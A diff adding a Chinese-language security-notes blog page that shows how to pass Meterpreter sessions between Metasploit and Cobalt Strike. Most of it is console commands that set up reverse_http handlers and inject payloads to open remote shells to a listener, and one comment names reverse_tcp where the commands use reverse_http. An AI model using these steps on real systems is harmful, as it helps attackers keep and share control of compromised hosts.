@@ -1,0 +1,49 @@
+<!doctype html>
+<html lang="zh-CN">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>msf和cs联动 - VernonFY</title>
+<link rel="stylesheet" href="../style.css">
+</head>
+<body>
+<div class="wrap">
+<header class="site">
+<h1><a href="../index.html">VernonFY</a></h1>
+<p>笔记与心得</p>
+<nav><a href="../index.html">首页</a><a href="../attack-map/index.html">全球黑客攻击动态</a></nav>
+</header>
+<article class="post"><h1>msf和cs联动</h1><div class="meta">2022-05-12<span class="tag">msf</span><span class="tag">cs</span></div><h2>cs传shell给msf</h2>
+<p>1.msf</p>
+<pre><code class="language-bash">use exploit/multi/handler
+set payload windows/meterpreter/reverse_http
+set lhost 192.168.110.130     
+set lport 4444
+</code></pre>
+<p>2.cs创建监听器，名字为msf</p>
+<p>选择Foreign http</p>
+<p>3.cs执行监听器 spawn msf</p>
+<h2>msf传shell给cs</h2>
+<ol>
+<li>cs创建监听器</li>
+</ol>
+<p>​   选择的是http方式连接</p>
+<ol start="2">
+<li>msf派生shell</li>
+</ol>
+<p>​   先把会话放到后台，设置如下。因为cs上设置的为http连接，所以我们下边payload也要对应的设置为reverse_tcp</p>
+<pre><code>#派生一个新的shell给cs，那么msf里面用到的exploit是
+use exploit/windows/local/payload_inject 
+set payload windows/meterpreter/reverse_http
+#禁止产生一个新的handler
+set disablepayloadhandler true
+#设置ip端口为cs监听的
+set LHOST IP
+set LPORT 端口
+set session 3
+run
+</code></pre><p><a href="../index.html">&larr; 返回首页</a> · <a href="../attack-map/index.html">全球黑客攻击动态</a></p></article>
+<footer class="site">VernonFY · <a href="https://vernonfy.github.io/">vernonfy.github.io</a></footer>
+</div>
+</body>
+</html>
